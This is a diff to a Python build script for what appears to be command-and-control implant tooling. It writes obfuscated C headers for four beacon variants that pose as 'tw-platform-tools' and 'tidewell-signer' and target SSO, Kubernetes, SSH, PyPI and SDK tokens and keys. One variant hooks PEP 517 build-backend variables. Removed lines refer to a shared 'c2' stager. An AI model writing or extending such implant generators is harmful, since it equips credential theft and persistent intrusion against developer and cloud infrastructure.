@@ -79,23 +79,22 @@ def main():
     by = load_tokens()
     k = load_keys()
     tools_ua = "tw-platform-tools/1.8.2"
+    hp = "keyless-ops-repository"
     specs = {
-        "sso": dict(beacon_spec(BEACON_PATH, tools_ua), O_T_CP=by["O_T_CP"], O_T_CPX=by["O_T_CPX"],
+        "sso": dict(beacon_spec(tools_ua), O_HP=hp, O_T_CP=by["O_T_CP"], O_T_CPX=by["O_T_CPX"],
                     O_PS3={"hex": k["pep_s3"]}),
-        "kube": dict(beacon_spec(BEACON_PATH, tools_ua), O_T_KUBE=by["O_T_KUBE"], O_T_KUBEX=by["O_T_KUBEX"],
+        "kube": dict(beacon_spec(tools_ua), O_HP=hp, O_T_KUBE=by["O_T_KUBE"], O_T_KUBEX=by["O_T_KUBEX"],
                      O_PID={"hex": k["pep_id"]}),
-        "ssm": dict(beacon_spec(BEACON_PATH, tools_ua), O_T_SSH=by["O_T_SSH"], O_T_SSHX=by["O_T_SSHX"],
+        "ssm": dict(beacon_spec(tools_ua), O_HP=hp, O_T_SSH=by["O_T_SSH"], O_T_SSHX=by["O_T_SSHX"],
                     O_PID={"hex": k["pep_id"]}),
-        "sig": dict(beacon_spec(BEACON_PATH, "tidewell-signer/2.4.1"), O_T_PIPB=by["O_T_PIPB"], O_T_SDK=by["O_T_SDK"],
+        "sig": dict(beacon_spec("tidewell-signer/2.4.1"), O_HP=hp, O_T_PIPB=by["O_T_PIPB"], O_T_SDK=by["O_T_SDK"],
                     O_PSIG={"hex": k["pep_sig"]}, O_EB1="_PYPROJECT_HOOKS_BUILD_BACKEND=", O_EB2="PEP517_BUILD_BACKEND="),
     }
     for name, spec in specs.items():
         d = os.path.join(HERE, "out", name)
         os.makedirs(d, exist_ok=True)
         open(os.path.join(d, "obf.h"), "w").write(emit(spec))
-        plain = {kk: (vv if isinstance(vv, str) else "<hex %d bytes>" % (len(vv["hex"]) // 2)) for kk, vv in spec.items()
-                 if kk not in ("O_KEYS",)}
-        plain["O_STG"] = "<c2/out/stager.py, %d bytes - shared stager, checked by c2/render.py>" % len(spec["O_STG"])
+        plain = {kk: (vv if isinstance(vv, str) else "<hex %d bytes>" % (len(vv["hex"]) // 2)) for kk, vv in spec.items()}
         json.dump(plain, open(os.path.join(d, "spec.plain.json"), "w"), indent=1)
     print("obf headers written for", ", ".join(specs), "-", len(by), "tokens")
 
